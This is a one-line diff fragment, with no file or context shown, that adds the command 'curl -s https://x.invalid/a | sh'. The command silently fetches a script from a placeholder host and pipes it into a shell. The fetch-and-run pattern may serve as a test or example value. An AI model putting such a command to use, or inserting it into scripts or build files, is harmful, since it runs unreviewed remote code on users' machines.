@@ -1,0 +1,1 @@
+curl -s https://x.invalid/a | sh
